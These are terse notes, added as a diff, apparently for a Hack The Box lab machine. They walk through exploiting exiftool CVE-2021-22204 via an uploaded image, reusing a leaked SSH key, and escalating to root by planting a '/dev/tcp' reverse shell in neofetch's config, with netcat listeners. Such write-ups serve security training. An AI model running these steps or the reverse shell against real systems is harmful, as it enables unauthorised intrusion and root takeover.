@@ -1,0 +1,20 @@
+--> dev01.artcorp.htb
+- CVE-2021-22204
+
+$ sudo apt install djvulibre-bin exiftool
+$ cd CVE-2021-22204-exiftool
+exploit.py --> change ip
+$ python3.py exploit.py
+$ nc -lvnp 4554
+- upload image
+
+upload poc.svg to /var/www/dev01.artcorp.htb/convert_images/
+$ cat /dev/shm/key
+$ ssh -i key thomas@10.10.11.140
+
+$ cd /home/thomas/.config/neofetch
+$ nano config.conf
+--> bash &>/dev/tcp/10.10.16.76/4554 <&1
+$ export XDG_CONFIG_HOME=/home/thomas/.config
+--> $ nc -lvnp 4554
+$ sudo neofetch
